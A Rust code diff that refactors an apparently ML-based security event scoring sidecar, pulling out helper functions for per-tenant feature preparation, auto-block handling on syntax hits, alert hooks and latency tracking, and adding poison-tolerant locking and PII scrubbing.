-                vec![0.0f32; sc.manifest.ctx_dim],
-                vec![0.0f32],
+        for w_lock in &sc.workers {
+            let mut w = lock_unpoisoned(w_lock);
+            let ids_t = Tensor::from_array(([1usize, warm_bucket], warm_ids.clone()))?;
+            let mask_t = Tensor::from_array(([1usize, warm_bucket], warm_mask.clone()))?;
+            let _ = w.enc_sess.run(ort::inputs![
+                "input_ids" => ids_t,
+                "attention_mask" => mask_t,
+            ])?;
+            let u_ten = Tensor::from_array(([1usize, sc.manifest.embed_dim], vec![0.0f32; sc.manifest.embed_dim]))?;
+            let f_ten = Tensor::from_array(([1usize, sc.manifest.ctx_dim], vec![0.0f32; sc.manifest.ctx_dim]))?;
+            let dt_ten = Tensor::from_array(([1usize], vec![0.0f32]))?;
+            let st_ten = Tensor::from_array((
+                [1usize, sc.manifest.num_heads, sc.manifest.head_state_dim],
                 vec![0.0f32; state_elems],
-                vec![-3.0f32],
-            );
+            ))?;
+            let zb_ten = Tensor::from_array(([1usize], vec![-3.0f32]))?;
+            let _ = w.step_sess.run(ort::inputs![
+                "u_t" => u_ten,
+                "f_t" => f_ten,
+                "dt_t" => dt_ten,
+                "state_prev" => st_ten,
+                "z_base_t" => zb_ten,
+            ])?;
         }
         Ok(sc)
     }
 
     pub fn attach_hooks(&self, dispatcher: Arc<HookDispatcher>) {
-        *self.hooks.lock().unwrap() = Some(dispatcher);
+        *lock_unpoisoned(&self.hooks) = Some(dispatcher);
+    }
+
+    pub async fn shutdown_hooks(&self, timeout: Duration) {
+        let dispatcher = lock_unpoisoned(&self.hooks).clone();
+        if let Some(d) = dispatcher {
+            d.shutdown_and_flush(timeout).await;
+        }
     }
 
     pub fn hooks_status_json(&self) -> serde_json::Value {
-        let dispatcher = self.hooks.lock().unwrap().clone();
+        let dispatcher = lock_unpoisoned(&self.hooks).clone();
         match dispatcher {
             Some(d) => d.status_json(),
             None => HookDispatcher::empty().status_json(),
@@ -656,11 +1113,26 @@ impl AldersonSidecar {
     }
 
     pub fn emit_test_hook(&self, hook_name: Option<&str>, tenant_id: &str) -> serde_json::Value {
-        let dispatcher = self.hooks.lock().unwrap().clone();
+        let dispatcher = lock_unpoisoned(&self.hooks).clone();
         match dispatcher {
             Some(d) => d.emit_test(hook_name, tenant_id),
             None => serde_json::json!({"status": "no_hooks_configured", "dispatched_hooks": 0}),
         }
+    }
+
+    fn emit_decision_hook(&self, decision: &ScoreDecision) {
+        let dispatcher = lock_unpoisoned(&self.hooks).clone();
+        if let Some(d) = dispatcher {
+            d.emit(decision);
+        }
+    }
+
+    fn record_latency(&self, latency_ms: f64) {
+        let mut lats = lock_unpoisoned(&self.latencies_ms);
+        if lats.len() == 1024 {
+            lats.pop_front();
+        }
+        lats.push_back(latency_ms);
     }
 
     fn pick_bucket(&self, max_tok_len: usize) -> usize {
@@ -683,7 +1155,7 @@ impl AldersonSidecar {
                 return guard;
             }
         }
-        self.workers[start].lock().unwrap()
+        lock_unpoisoned(&self.workers[start])
     }
 
     pub fn encode_batch_raw(&self, texts: &[String]) -> Result<(Vec<f32>, Vec<f32>, usize)> {
@@ -812,6 +1284,259 @@ impl AldersonSidecar {
         Ok((ev_l.to_vec(), ent_l.to_vec(), stg_l.to_vec(), st_next.to_vec()))
     }
 
+    fn handle_stage1_syntax_hit(
+        &self,
+        req: &ScoreEventRequest,
+        surface: String,
+        target_id: String,
+        syntax_evidence: String,
+        now_ts: f64,
+        latency_ms: f64,
+    ) -> ScoreDecision {
+        let state_elems = self.manifest.num_heads * self.manifest.head_state_dim;
+        let (is_al, top_evidence) = {
+            let mut reg = lock_unpoisoned(&self.tenants);
+            let tenant = reg.get_or_create(&req.tenant_id);
+            let is_al = tenant.allowlist_entities.contains(&req.entity_id);
+            if is_al {
+                (true, Vec::new())
+            } else {
+                let slot = tenant.touch_actor(&req.entity_id, state_elems, now_ts, self.max_entities);
+                slot.last_ts = now_ts;
+                slot.high_hits = slot.high_hits.saturating_add(1);
+                slot.last_ent_score = 6.0;
+                slot.evidence.push(EvidenceItem {
+                    ts: now_ts,
+                    surface: surface.clone(),
+                    event_score: 6.0,
+                    entity_score: 6.0,
+                    delta_score: 6.0,
+                    top_stage: "initial_access".to_string(),
+                    syntax_evidence: syntax_evidence.clone(),
+                });
+                slot.evidence.truncate(5);
+                (false, slot.evidence.iter().take(3).cloned().collect())
+            }
+        };
+        let tier = if is_al { "allowlisted" } else { "auto_block" }.to_string();
+        self.total_events
+            .fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+        if tier == "auto_block" {
+            self.auto_blocks
+                .fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+        }
+        self.record_latency(latency_ms);
+        let decision = ScoreDecision {
+            tenant_id: req.tenant_id.clone(),
+            entity_id: req.entity_id.clone(),
+            target_id,
+            ts: now_ts,
+            dt_sec: 0.0,
+            surface,
+            tier,
+            event_score: 6.0,
+            entity_score: 6.0,
+            target_entity_score: 6.0,
+            base_score: 6.0,
+            syntax_hit: true,
+            syntax_evidence,
+            active_stages: vec![("initial_access".to_string(), 0.99)],
+            latency_ms,
+            top_evidence,
+        };
+        self.emit_decision_hook(&decision);
+        decision
+    }
+
+    #[allow(clippy::too_many_arguments)]
+    fn prepare_context_in_tenant(
+        &self,
+        tenant: &mut TenantStore,
+        req: &ScoreEventRequest,
+        canon: &str,
+        surface: &str,
+        target_id: &str,
+        syntax_flags: &[f32; 8],
+        sql_in_prose: bool,
+        now_ts: f64,
+    ) -> PreparedContext {
+        let state_elems = self.manifest.num_heads * self.manifest.head_state_dim;
+        let is_al = tenant.allowlist_entities.contains(&req.entity_id);
+        let thr_off = *tenant.threshold_offsets.get(surface).unwrap_or(&0.0);
+
+        let slot = tenant.touch_actor(&req.entity_id, state_elems, now_ts, self.max_entities);
+        let dt = (now_ts - slot.last_ts).max(0.0) as f32;
+        let prev_err = slot.last_was_err;
+        slot.last_ts = now_ts;
+
+        let mut f = [0.0f32; CONTEXT_FEATURE_DIM];
+        f[..8].copy_from_slice(syntax_flags);
+
+        let is_denied = self.detectors.denied_re.is_match(canon)
+            || matches!(req.http_status, Some(401) | Some(403));
+        let is_4xx = matches!(req.http_status, Some(400..=499)) || is_denied;
+        let is_5xx = matches!(req.http_status, Some(500..=599));
+        let is_2xx = matches!(req.http_status, Some(200..=299))
+            || (canon.contains("status=Success") && !is_denied);
+        let is_priv = self.detectors.priv_re.is_match(canon);
+        f[8] = if is_2xx { 1.0 } else { 0.0 };
+        f[9] = if is_4xx { 1.0 } else { 0.0 };
+        f[10] = if is_5xx { 1.0 } else { 0.0 };
+        f[11] = if is_denied { 1.0 } else { 0.0 };
+        f[12] = if is_priv { 1.0 } else { 0.0 };
+        f[13] = if prev_err && is_2xx { 1.0 } else { 0.0 };
+        slot.last_was_err = is_4xx || is_5xx || is_denied;
+
+        let surf_idx = match surface {
+            "http_waf" => 14,
+            "cloud_iam" => 15,
+            "host_ebpf" => 16,
+            "mcp_agent" => 17,
+            _ => 15,
+        };
+        f[surf_idx] = 1.0;
+
+        let age_days = ((now_ts - slot.first_ts).max(0.0) / 86400.0) as f32;
+        f[18] = 0.0;
+        f[19] = 1.0 / (1.0 + 0.5 * (slot.win_events.len() as f32));
+        f[20] = ((1.0 + age_days).ln() / 5.5).min(1.0);
+        f[21] = if self.detectors.auto_role_re.is_match(&req.entity_role)
+            || req.route_expected_prose
+            || sql_in_prose
+        {
+            1.0
+        } else {
+            0.0
+        };
+        f[22] = req.asset_criticality.clamp(0.0, 1.0);
+
+        f[23] = ((1.0 + dt).ln() / 8.0).min(1.0);
+        f[24] = if dt > 0.0 && dt < 2.0 { 1.0 } else { 0.0 };
+        f[25] = if (10.0..=60.0).contains(&dt) { 1.0 } else { 0.0 };
+        f[26] = if dt > 300.0 { 1.0 } else { 0.0 };
+        f[27] = if self.detectors.egress_re.is_match(canon) { 1.0 } else { 0.0 };
+
+        let cur_op = self
+            .detectors
+            .op_re
+            .captures(canon)
+            .map(|c| c[1].to_string())
+            .unwrap_or_default();
+        let cutoff_15m = now_ts - 900.0;
+        let cutoff_1m = now_ts - 60.0;
+        while let Some(front) = slot.win_events.front() {
+            if front.0 < cutoff_15m {
+                slot.win_events.pop_front();
+            } else {
+                break;
+            }
+        }
+        let prior_err_15m = slot.win_events.iter().filter(|x| x.3).count();
+        let prior_err_ops: HashSet<&str> = slot
+            .win_events
+            .iter()
+            .filter(|x| x.3 && !x.1.is_empty())
+            .map(|x| x.1.as_str())
+            .collect();
+        let rec2priv = prior_err_15m >= 2 && prior_err_ops.len() >= 2 && is_priv && is_2xx;
+        if slot.win_events.len() == 64 {
+            slot.win_events.pop_front();
+        }
+        slot.win_events.push_back((
+            now_ts,
+            cur_op.clone(),
+            target_id.to_string(),
+            is_denied,
+            is_priv,
+        ));
+
+        let cnt_15m = slot.win_events.len() as f32;
+        let cnt_1m = slot.win_events.iter().filter(|x| x.0 >= cutoff_1m).count() as f32;
+        let uniq_ops_len = slot
+            .win_events
+            .iter()
+            .filter(|x| !x.1.is_empty())
+            .map(|x| x.1.as_str())
+            .collect::<HashSet<&str>>()
+            .len();
+        let uniq_tgts_len = slot
+            .win_events
+            .iter()
+            .filter(|x| !x.2.starts_with("surface:"))
+            .map(|x| x.2.as_str())
+            .collect::<HashSet<&str>>()
+            .len();
+        let err_15m = slot.win_events.iter().filter(|x| x.3).count() as f32;
+        let err_1m = slot
+            .win_events
+            .iter()
+            .filter(|x| x.3 && x.0 >= cutoff_1m)
+            .count();
+        let priv_15m = slot.win_events.iter().filter(|x| x.4).count() as f32;
+
+        let burst = ((cnt_1m - slot.ewma_rate_1m) / (1.0 + slot.ewma_rate_1m)).max(0.0);
+        slot.ewma_rate_1m = if slot.ewma_rate_1m > 0.0 {
+            0.85 * slot.ewma_rate_1m + 0.15 * cnt_1m
+        } else {
+            cnt_1m
+        };
+
+        let prev_op_owned = slot.last_op.clone();
+        if !cur_op.is_empty() {
+            slot.last_op = cur_op.clone();
+        }
+        let prior_hi = slot.high_hits;
+        let prev_ent_s = slot.last_ent_score;
+        let mut a_st = slot.state_f32();
+
+        let trans_rarity = if !prev_op_owned.is_empty() && !cur_op.is_empty() && prev_op_owned != cur_op {
+            tenant.record_transition(format!("{}->{}", prev_op_owned, cur_op))
+        } else {
+            0.0
+        };
+
+        f[28] = ((1.0 + cnt_1m).ln() / 4.5).min(1.0);
+        f[29] = ((1.0 + cnt_15m).ln() / 5.5).min(1.0);
+        f[30] = (burst / 5.0).min(1.0);
+        f[31] = ((1.0 + uniq_ops_len as f32).ln() / 3.2).min(1.0);
+        f[32] = ((1.0 + uniq_tgts_len as f32).ln() / 3.5).min(1.0);
+        f[33] = err_15m / cnt_15m.max(1.0);
+        f[34] = if rec2priv { 1.0 } else { 0.0 };
+        f[35] = trans_rarity;
+        f[36] = ((1.0 + priv_15m).ln() / 3.2).min(1.0);
+
+        let t_st: Vec<f32> = match tenant.targets.get(target_id) {
+            Some(v) => v.iter().map(|x| x.to_f32()).collect(),
+            None => vec![0.0f32; state_elems],
+        };
+        let t_dt = tenant.record_target_ts(target_id, now_ts);
+
+        if target_id.starts_with("pod:") || target_id.starts_with("host:") || target_id.starts_with("res:") {
+            let hs = self.manifest.head_state_dim;
+            for h_i in 0..self.manifest.num_heads {
+                let base = h_i * hs;
+                for r_i in 208..hs {
+                    if t_st[base + r_i] > a_st[base + r_i] {
+                        a_st[base + r_i] = t_st[base + r_i];
+                    }
+                }
+            }
+        }
+
+        PreparedContext {
+            f_vec: f[..self.manifest.ctx_dim].to_vec(),
+            dt_sec: dt,
+            actor_state_prev: a_st,
+            target_state_prev: t_st,
+            target_dt: t_dt,
+            prior_hi,
+            prev_ent_s,
+            is_al,
+            thr_off,
+            err_1m,
+        }
+    }
+
     pub fn score_event(&self, req: &ScoreEventRequest) -> Result<ScoreDecision> {
         let t0 = Instant::now();
         let now_ts = req.ts.unwrap_or_else(|| {
@@ -831,11 +1556,12 @@ impl AldersonSidecar {
                 .nth(1)
                 .unwrap_or("/");
             let clean_path = path_seg.split('?').next().unwrap_or(path_seg);
-            let target_id = req
+            let raw_target = req
                 .target_id
                 .clone()
                 .filter(|t| !t.trim().is_empty())
                 .unwrap_or_else(|| format!("route:{}", truncate_utf8(clean_path, 80)));
+            let target_id = self.detectors.scrub_pii(&raw_target);
             let latency_ms = t0.elapsed().as_secs_f64() * 1000.0;
             self.total_events
                 .fetch_add(1, std::sync::atomic::Ordering::Relaxed);
@@ -874,78 +1600,14 @@ impl AldersonSidecar {
         // defending against attack-flood CPU exhaustion while still updating entity state & hooks.
         if surface == "http_waf" && syntax_hit {
             let latency_ms = t0.elapsed().as_secs_f64() * 1000.0;
-            let top_evidence = {
-                let mut tmap = self.tenants.lock().unwrap();
-                let tenant = tmap
-                    .entry(req.tenant_id.clone())
-                    .or_insert_with(TenantStore::new);
-                if tenant.allowlist_entities.contains(&req.entity_id) {
-                    Vec::new()
-                } else {
-                    let state_elems = self.manifest.num_heads * self.manifest.head_state_dim;
-                    if !tenant.actors.contains_key(&req.entity_id) {
-                        if tenant.actors.len() >= self.max_entities {
-                            if let Some(old_k) = tenant.actor_order.pop_front() {
-                                tenant.actors.remove(&old_k);
-                            }
-                        }
-                        tenant.actor_order.push_back(req.entity_id.clone());
-                        tenant
-                            .actors
-                            .insert(req.entity_id.clone(), EntitySlot::new(state_elems, now_ts));
-                    }
-                    let slot = tenant.actors.get_mut(&req.entity_id).unwrap();
-                    slot.high_hits += 1;
-                    slot.last_ent_score = 6.0;
-                    slot.evidence.push(EvidenceItem {
-                        ts: now_ts,
-                        surface: surface.clone(),
-                        event_score: 6.0,
-                        entity_score: 6.0,
-                        delta_score: 6.0,
-                        top_stage: "initial_access".to_string(),
-                        syntax_evidence: syntax_evidence.clone(),
-                    });
-                    slot.evidence.truncate(5);
-                    slot.evidence.iter().take(3).cloned().collect()
-                }
-            };
-            let is_al = {
-                let tmap = self.tenants.lock().unwrap();
-                tmap.get(&req.tenant_id)
-                    .map(|t| t.allowlist_entities.contains(&req.entity_id))
-                    .unwrap_or(false)
-            };
-            let tier = if is_al { "allowlisted" } else { "auto_block" }.to_string();
-            self.total_events
-                .fetch_add(1, std::sync::atomic::Ordering::Relaxed);
-            if tier == "auto_block" {
-                self.auto_blocks
-                    .fetch_add(1, std::sync::atomic::Ordering::Relaxed);
-            }
-            let decision = ScoreDecision {
-                tenant_id: req.tenant_id.clone(),
-                entity_id: req.entity_id.clone(),
-                target_id,
-                ts: now_ts,
-                dt_sec: 0.0,
+            return Ok(self.handle_stage1_syntax_hit(
+                req,
                 surface,
-                tier,
-                event_score: 6.0,
-                entity_score: 6.0,
-                target_entity_score: 6.0,
-                base_score: 6.0,
-                syntax_hit: true,
+                target_id,
                 syntax_evidence,
-                active_stages: vec![("initial_access".to_string(), 0.99)],
+                now_ts,
                 latency_ms,
-                top_evidence,
-            };
-            let dispatcher = self.hooks.lock().unwrap().clone();
-            if let Some(dispatcher) = dispatcher {
-                dispatcher.emit(&decision);
-            }
-            return Ok(decision);
+            ));
         }
 
         // Stage-1.5 fast inline pre-filter: short-circuits clearly benign HTTP traffic
@@ -988,185 +1650,19 @@ impl AldersonSidecar {
         }
 
         let state_elems = self.manifest.num_heads * self.manifest.head_state_dim;
-        let (f_vec, dt_sec, actor_state_prev, target_state_prev, target_dt, prior_hi, prev_ent_s, is_al, thr_off, err_1m) = {
-            let mut tmap = self.tenants.lock().unwrap();
-            let tenant = tmap
-                .entry(req.tenant_id.clone())
-                .or_insert_with(TenantStore::new);
-            let is_al = tenant.allowlist_entities.contains(&req.entity_id);
-            let thr_off = *tenant.threshold_offsets.get(&surface).unwrap_or(&0.0);
-
-            if !tenant.actors.contains_key(&req.entity_id) {
-                if tenant.actors.len() >= self.max_entities {
-                    if let Some(old_k) = tenant.actor_order.pop_front() {
-                        tenant.actors.remove(&old_k);
-                    }
-                }
-                tenant.actor_order.push_back(req.entity_id.clone());
-                tenant
-                    .actors
-                    .insert(req.entity_id.clone(), EntitySlot::new(state_elems, now_ts));
-            }
-            let slot = tenant.actors.get_mut(&req.entity_id).unwrap();
-            let dt = (now_ts - slot.last_ts).max(0.0) as f32;
-            let prev_err = slot.last_was_err;
-            slot.last_ts = now_ts;
-
-            let mut f = [0.0f32; CONTEXT_FEATURE_DIM];
-            f[..8].copy_from_slice(&syntax_flags);
-
-            let is_denied = self.detectors.denied_re.is_match(&canon)
-                || matches!(req.http_status, Some(401) | Some(403));
-            let is_4xx = matches!(req.http_status, Some(400..=499)) || is_denied;
-            let is_5xx = matches!(req.http_status, Some(500..=599));
-            let is_2xx = matches!(req.http_status, Some(200..=299))
-                || (canon.contains("status=Success") && !is_denied);
-            let is_priv = self.detectors.priv_re.is_match(&canon);
-            f[8] = if is_2xx { 1.0 } else { 0.0 };
-            f[9] = if is_4xx { 1.0 } else { 0.0 };
-            f[10] = if is_5xx { 1.0 } else { 0.0 };
-            f[11] = if is_denied { 1.0 } else { 0.0 };
-            f[12] = if is_priv { 1.0 } else { 0.0 };
-            f[13] = if prev_err && is_2xx { 1.0 } else { 0.0 };
-            slot.last_was_err = is_4xx || is_5xx || is_denied;
-
-            let surf_idx = match surface.as_str() {
-                "http_waf" => 14,
-                "cloud_iam" => 15,
-                "host_ebpf" => 16,
-                "mcp_agent" => 17,
-                _ => 15,
-            };
-            f[surf_idx] = 1.0;
-
-            let age_days = ((now_ts - slot.first_ts).max(0.0) / 86400.0) as f32;
-            f[18] = 0.0;
-            f[19] = 1.0 / (1.0 + 0.5 * (slot.win_events.len() as f32));
-            f[20] = ((1.0 + age_days).ln() / 5.5).min(1.0);
-            f[21] = if self.detectors.auto_role_re.is_match(&req.entity_role)
-                || req.route_expected_prose
-                || sql_in_prose
-            {
-                1.0
-            } else {
-                0.0
-            };
-            f[22] = req.asset_criticality.clamp(0.0, 1.0);
-
-            f[23] = ((1.0 + dt).ln() / 8.0).min(1.0);
-            f[24] = if dt > 0.0 && dt < 2.0 { 1.0 } else { 0.0 };
-            f[25] = if (10.0..=60.0).contains(&dt) { 1.0 } else { 0.0 };
-            f[26] = if dt > 300.0 { 1.0 } else { 0.0 };
-            f[27] = if self.detectors.egress_re.is_match(&canon) { 1.0 } else { 0.0 };
-
-            let cur_op = self
-                .detectors
-                .op_re
-                .captures(&canon)
-                .map(|c| c[1].to_string())
-                .unwrap_or_default();
-            let cutoff_15m = now_ts - 900.0;
-            let cutoff_1m = now_ts - 60.0;
-            while let Some(front) = slot.win_events.front() {
-                if front.0 < cutoff_15m {
-                    slot.win_events.pop_front();
-                } else {
-                    break;
-                }
-            }
-            let prior_err_15m = slot.win_events.iter().filter(|x| x.3).count();
-            let prior_err_ops: HashSet<&str> = slot
-                .win_events
-                .iter()
-                .filter(|x| x.3 && !x.1.is_empty())
-                .map(|x| x.1.as_str())
-                .collect();
-            let rec2priv = prior_err_15m >= 2 && prior_err_ops.len() >= 2 && is_priv && is_2xx;
-            if slot.win_events.len() == 64 {
-                slot.win_events.pop_front();
-            }
-            slot.win_events
-                .push_back((now_ts, cur_op.clone(), target_id.clone(), is_denied, is_priv));
-
-            let cnt_15m = slot.win_events.len() as f32;
-            let cnt_1m = slot.win_events.iter().filter(|x| x.0 >= cutoff_1m).count() as f32;
-            let uniq_ops: HashSet<&str> = slot
-                .win_events
-                .iter()
-                .filter(|x| !x.1.is_empty())
-                .map(|x| x.1.as_str())
-                .collect();
-            let uniq_tgts: HashSet<&str> = slot
-                .win_events
-                .iter()
-                .filter(|x| !x.2.starts_with("surface:"))
-                .map(|x| x.2.as_str())
-                .collect();
-            let err_15m = slot.win_events.iter().filter(|x| x.3).count() as f32;
-            let err_1m = slot
-                .win_events
-                .iter()
-                .filter(|x| x.3 && x.0 >= cutoff_1m)
-                .count();
-            let priv_15m = slot.win_events.iter().filter(|x| x.4).count() as f32;
-
-            let burst = ((cnt_1m - slot.ewma_rate_1m) / (1.0 + slot.ewma_rate_1m)).max(0.0);
-            slot.ewma_rate_1m = if slot.ewma_rate_1m > 0.0 {
-                0.85 * slot.ewma_rate_1m + 0.15 * cnt_1m
-            } else {
-                cnt_1m
-            };
-
-            let prev_op_owned = slot.last_op.clone();
-            if !cur_op.is_empty() {
-                slot.last_op = cur_op.clone();
-            }
-            let prior_hi = slot.high_hits;
-            let prev_ent_s = slot.last_ent_score;
-            let mut a_st = slot.state_f32();
-
-            let mut trans_rarity = 0.0f32;
-            if !prev_op_owned.is_empty() && !cur_op.is_empty() && prev_op_owned != cur_op {
-                let bg = format!("{}->{}", prev_op_owned, cur_op);
-                let cnt = *tenant.op_transitions.get(&bg).unwrap_or(&0);
-                trans_rarity = 1.0 / (1.0 + cnt as f32).sqrt();
-                tenant.op_transitions.insert(bg, cnt + 1);
-            }
-
-            f[28] = ((1.0 + cnt_1m).ln() / 4.5).min(1.0);
-            f[29] = ((1.0 + cnt_15m).ln() / 5.5).min(1.0);
-            f[30] = (burst / 5.0).min(1.0);
-            f[31] = ((1.0 + uniq_ops.len() as f32).ln() / 3.2).min(1.0);
-            f[32] = ((1.0 + uniq_tgts.len() as f32).ln() / 3.5).min(1.0);
-            f[33] = err_15m / cnt_15m.max(1.0);
-            f[34] = if rec2priv { 1.0 } else { 0.0 };
-            f[35] = trans_rarity;
-            f[36] = ((1.0 + priv_15m).ln() / 3.2).min(1.0);
-
-            let t_prev_fp16 = tenant.targets.get(&target_id);
-            let t_st: Vec<f32> = match t_prev_fp16 {
-                Some(v) => v.iter().map(|x| x.to_f32()).collect(),
-                None => vec![0.0f32; state_elems],
-            };
-            let t_dt = match tenant.target_ts.get(&target_id) {
-                Some(&prev_t) => (now_ts - prev_t).max(0.0) as f32,
-                None => 0.0,
-            };
-            tenant.target_ts.insert(target_id.clone(), now_ts);
-
-            if target_id.starts_with("pod:") || target_id.starts_with("host:") || target_id.starts_with("res:") {
-                let hs = self.manifest.head_state_dim;
-                for h_i in 0..self.manifest.num_heads {
-                    let base = h_i * hs;
-                    for r_i in 208..hs {
-                        if t_st[base + r_i] > a_st[base + r_i] {
-                            a_st[base + r_i] = t_st[base + r_i];
-                        }
-                    }
-                }
-            }
-
-            (f[..self.manifest.ctx_dim].to_vec(), dt, a_st, t_st, t_dt, prior_hi, prev_ent_s, is_al, thr_off, err_1m)
+        let ctx = {
+            let mut reg = lock_unpoisoned(&self.tenants);
+            let tenant = reg.get_or_create(&req.tenant_id);
+            self.prepare_context_in_tenant(
+                tenant,
+                req,
+                &canon,
+                &surface,
+                &target_id,
+                &syntax_flags,
+                sql_in_prose,
+                now_ts,
+            )
         };
 
         let max_tok = if surface == "http_waf" {
@@ -1181,13 +1677,13 @@ impl AldersonSidecar {
         let mut u2 = Vec::with_capacity(u_vec.len() * 2);
         u2.extend_from_slice(&u_vec);
         u2.extend_from_slice(&u_vec);
-        let mut f2 = Vec::with_capacity(f_vec.len() * 2);
-        f2.extend_from_slice(&f_vec);
-        f2.extend_from_slice(&f_vec);
-        let dt2 = vec![dt_sec, target_dt];
+        let mut f2 = Vec::with_capacity(ctx.f_vec.len() * 2);
+        f2.extend_from_slice(&ctx.f_vec);
+        f2.extend_from_slice(&ctx.f_vec);
+        let dt2 = vec![ctx.dt_sec, ctx.target_dt];
         let mut st2 = Vec::with_capacity(state_elems * 2);
-        st2.extend_from_slice(&actor_state_prev);
-        st2.extend_from_slice(&target_state_prev);
+        st2.extend_from_slice(&ctx.actor_state_prev);
+        st2.extend_from_slice(&ctx.target_state_prev);
         let zb2 = vec![base_score, base_score];
 
         let (ev_s, ent_s, stg_s, st_next) = self.step_state_raw(2, u2, f2, dt2, st2, zb2)?;
@@ -1222,22 +1718,22 @@ impl AldersonSidecar {
             && self.detectors.cloud_tamper_re.is_match(&canon);
         let is_http_auth_bruteforce = surface == "http_waf"
             && matches!(req.http_status, Some(401) | Some(403))
-            && err_1m >= 10;
-        let ent_thr = self.manifest.default_threshold.max(0.0) + thr_off;
+            && ctx.err_1m >= 10;
+        let ent_thr = self.manifest.default_threshold.max(0.0) + ctx.thr_off;
         let is_borderline = eff_ent_score >= ent_thr && !is_benign_sql_prose;
         let neural_auto_block = self.should_neural_auto_block(
             &surface,
             is_benign_sql_prose,
             base_score,
             pf_score_opt,
-            thr_off,
+            ctx.thr_off,
         );
         let syntax_evidence = if !syntax_hit && neural_auto_block {
             format!("neural:high_conf(z={:.2})", base_score)
         } else {
             syntax_evidence
         };
-        let tier = if is_al {
+        let tier = if ctx.is_al {
             "allowlisted"
         } else if is_benign_sql_prose {
             "allow"
@@ -1246,7 +1742,7 @@ impl AldersonSidecar {
         } else if is_cloud_audit_tamper
             || is_http_auth_bruteforce
             || eff_ent_score >= ent_thr + 0.85
-            || (is_borderline && prior_hi >= 1)
+            || (is_borderline && ctx.prior_hi >= 1)
         {
             "incident_page"
         } else if is_borderline || event_score >= ent_thr - 1.0 {
@@ -1258,42 +1754,45 @@ impl AldersonSidecar {
         }
         .to_string();
 
-        let delta_s = eff_ent_score - prev_ent_s;
+        let delta_s = eff_ent_score - ctx.prev_ent_s;
         let top_stage = active_stages
             .first()
             .map(|x| x.0.clone())
             .unwrap_or_else(|| "none".to_string());
 
         let top_evidence = {
-            let mut tmap = self.tenants.lock().unwrap();
-            let tenant = tmap.get_mut(&req.tenant_id).unwrap();
-            let slot = tenant.actors.get_mut(&req.entity_id).unwrap();
-            if !is_benign_sql_prose {
-                slot.set_state_f32(&st_next[..state_elems]);
-                slot.last_ent_score = eff_ent_score;
-                if is_borderline {
-                    slot.high_hits += 1;
+            let mut reg = lock_unpoisoned(&self.tenants);
+            let tenant = reg.get_or_create(&req.tenant_id);
+            let out_ev = if let Some(slot) = tenant.actors.get_mut(&req.entity_id) {
+                if !is_benign_sql_prose {
+                    slot.set_state_f32(&st_next[..state_elems]);
+                    slot.last_ent_score = eff_ent_score;
+                    if is_borderline {
+                        slot.high_hits = slot.high_hits.saturating_add(1);
+                    }
+                    if syntax_hit || is_borderline || delta_s >= 0.5 {
+                        slot.evidence.push(EvidenceItem {
+                            ts: now_ts,
+                            surface: surface.clone(),
+                            event_score,
+                            entity_score: eff_ent_score,
+                            delta_score: delta_s,
+                            top_stage,
+                            syntax_evidence: syntax_evidence.clone(),
+                        });
+                        slot.evidence.sort_by(|a, b| {
+                            b.delta_score
+                                .partial_cmp(&a.delta_score)
+                                .unwrap_or(std::cmp::Ordering::Equal)
+                        });
+                        slot.evidence.truncate(5);
+                    }
                 }
-                if syntax_hit || is_borderline || delta_s >= 0.5 {
-                    slot.evidence.push(EvidenceItem {
-                        ts: now_ts,
-                        surface: surface.clone(),
-                        event_score,
-                        entity_score: eff_ent_score,
-                        delta_score: delta_s,
-                        top_stage,
-                        syntax_evidence: syntax_evidence.clone(),
-                    });
-                    slot.evidence.sort_by(|a, b| {
-                        b.delta_score
-                            .partial_cmp(&a.delta_score)
-                            .unwrap_or(std::cmp::Ordering::Equal)
-                    });
-                    slot.evidence.truncate(5);
+                if matches!(tier.as_str(), "auto_block" | "incident_page" | "verify") {
+                    slot.evidence.iter().take(3).cloned().collect()
+                } else {
+                    Vec::new()
                 }
-            }
-            let out_ev = if matches!(tier.as_str(), "auto_block" | "incident_page" | "verify") {
-                slot.evidence.iter().take(3).cloned().collect()
             } else {
                 Vec::new()
             };
@@ -1302,7 +1801,7 @@ impl AldersonSidecar {
                     .iter()
                     .map(|&v| f16::from_f32(v))
                     .collect();
-                tenant.targets.insert(target_id.clone(), t_fp16);
+                tenant.set_target_state(&target_id, t_fp16);
             }
             out_ev
         };
@@ -1314,20 +1813,14 @@ impl AldersonSidecar {
         } else if tier == "incident_page" {
             self.incident_pages.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
         }
-        {
-            let mut lats = self.latencies_ms.lock().unwrap();
-            if lats.len() == 1024 {
-                lats.pop_front();
-            }
-            lats.push_back(latency_ms);
-        }
+        self.record_latency(latency_ms);
 
         let decision = ScoreDecision {
             tenant_id: req.tenant_id.clone(),
             entity_id: req.entity_id.clone(),
             target_id,
             ts: now_ts,
-            dt_sec,
+            dt_sec: ctx.dt_sec,
             surface,
             tier,
             event_score,
@@ -1340,10 +1833,7 @@ impl AldersonSidecar {
             latency_ms,
             top_evidence,
         };
-        let dispatcher = self.hooks.lock().unwrap().clone();
-        if let Some(dispatcher) = dispatcher {
-            dispatcher.emit(&decision);
-        }
+        self.emit_decision_hook(&decision);
         Ok(decision)
     }
 
@@ -1386,8 +1876,9 @@ impl AldersonSidecar {
 
     /// High-throughput micro-batched scoring for `/v1/score/batch` and `--eval-jsonl`.
     /// Resolves Stage-0 Safe Fast-Path (~1.5 us), Stage-1 Lexical Auto-Block (~20 us), and
-    /// Stage-1.5 L2-Cache Cascade (~8 us) immediately, then length-sorts and micro-batches
-    /// remaining neural requests for 5-10x higher CPU RPS and sub-2ms p99 latency!
+    /// Stage-1.5 pre-filter (~8 us) immediately, then length-buckets neural encoder calls and
+    /// wave-steps stateful entity transitions in chronological arrival order with full feature,
+    /// allowlist, target-correlation, and alert-hook parity with `score_event`.
     pub fn score_events_batch(&self, reqs: &[ScoreEventRequest]) -> Result<Vec<ScoreDecision>> {
         let n = reqs.len();
         let mut out: Vec<Option<ScoreDecision>> = vec![None; n];
@@ -1401,11 +1892,13 @@ impl AldersonSidecar {
             sql_in_prose: bool,
             pf_score: Option<f32>,
             enc: Option<tokenizers::Encoding>,
-            t0: Instant,
+            u_emb: Vec<f32>,
+            base_score: f32,
+            enc_latency_ms: f64,
         }
         let mut pending: Vec<Pending> = Vec::new();
 
-        // Pass 1: zero-ONNX Stage-0 Safe Fast-Path & Stage-1 Lexical Auto-Block
+        // Pass 1: zero-ONNX Stage-0 Safe Fast-Path, Stage-1 Lexical Auto-Block, & Stage-1.5 pre-filter
